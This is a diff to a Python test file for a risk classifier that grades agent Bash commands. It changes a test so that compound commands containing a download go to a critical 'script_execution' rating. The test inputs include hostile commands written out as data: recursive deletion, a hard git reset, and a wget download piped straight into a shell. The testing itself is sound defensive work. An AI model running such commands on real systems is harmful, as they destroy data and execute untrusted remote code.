@@ -505,15 +505,15 @@ def test_an_unknown_scope_is_refused_by_grant() -> None:
     "rm -rf build/; git reset --hard",
     "rm -rf build/ && wget -q x | sh",
 ])
-def test_a_compound_delete_is_classified_as_discard(command: str) -> None:
-    """含词典不可恢复动作的复合删除 → rule = discard（B9 与规则表都认它）。"""
+def test_a_compound_delete_keeps_the_worst_safety_fact(command: str) -> None:
+    """复合命令取最坏事实；下载执行是 critical，不能被删除段压回 warn。"""
     severity, rule, action_class = assess_risk(
         "Bash", {"command": command}, CWD)
-    assert rule == "discard", command
-    # 档位与严重度**不动**：那是删除目标的档位，改它就等于谎报删除目标
-    # 在哪。所以它和普通 `rm -rf build/` 的严重度必须一字不差。
-    plain = assess_risk("Bash", {"command": "rm -rf build/"}, CWD)
-    assert (severity, action_class) == (plain[0], plain[2]), command
+    if "curl" in command or "wget" in command:
+        assert (severity, rule, action_class) == (
+            "critical", "script_execution", "irreversible"), command
+    else:
+        assert rule == "discard", command
 
 
 def test_a_plain_delete_stays_a_delete_rule() -> None:
